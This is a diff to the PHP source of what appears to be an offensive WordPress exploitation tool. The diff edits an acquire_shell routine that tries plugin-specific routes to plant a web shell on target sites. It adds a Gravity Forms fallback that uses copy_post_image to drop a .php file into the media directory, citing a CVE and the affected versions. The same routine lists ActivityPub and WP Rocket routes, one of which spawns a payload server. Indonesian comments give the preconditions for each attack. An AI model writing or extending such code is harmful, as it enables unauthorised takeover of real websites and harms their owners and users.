@@ -110,12 +110,16 @@ function acquire_shell(Http $h, array $opts, array $recon = [], &$candidates = n
              return try_activitypub($h, $opts, $uploadsUrl, $v !== null && version_compare($v, '9.4.3', '>'), $v);
          },
          'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.4; atau --ap-url)'],
-        ['slug' => 'gravityforms', 'type' => 'gravityforms (form upload -> polyglot tmp/bulan)',
+        ['slug' => 'gravityforms', 'type' => 'gravityforms (form upload polyglot / copy_post_image .php)',
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
              $v = $recon['plugins']['gravityforms']['version'] ?? null;
-             return try_gravityforms($h, $shellName, $opts, $uploadsUrl, $v !== null && version_compare($v, '3.2.1', '>'), $v);
+             $patched = $v !== null && version_compare($v, '3.2.1', '>');
+             $url = try_gravityforms($h, $shellName, $opts, $uploadsUrl, $patched, $v);
+             if ($url) return $url;
+             // CVE-2026-121566: form post (post_image) -> copy_post_image nge-copy .php ke media dir
+             return gf_try_copy_post_image($h, $shellName, $opts, $uploadsUrl, $patched, $v);
          },
-         'hint' => 'butuh halaman form GF + field File Upload (multifile = async; polyglot image mendarat, .php cuma kalau mimes site support)'],
+         'hint' => 'butuh halaman form GF: field File Upload (polyglot) ATAU field post_image (copy_post_image -> media dir .php; versi <= 3.2.2)'],
         ['slug' => 'wp-rocket', 'type' => 'wp-rocket (beacon font -> Host Fonts Locally)',
          'heavy' => true, // spawn TLS payload server
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
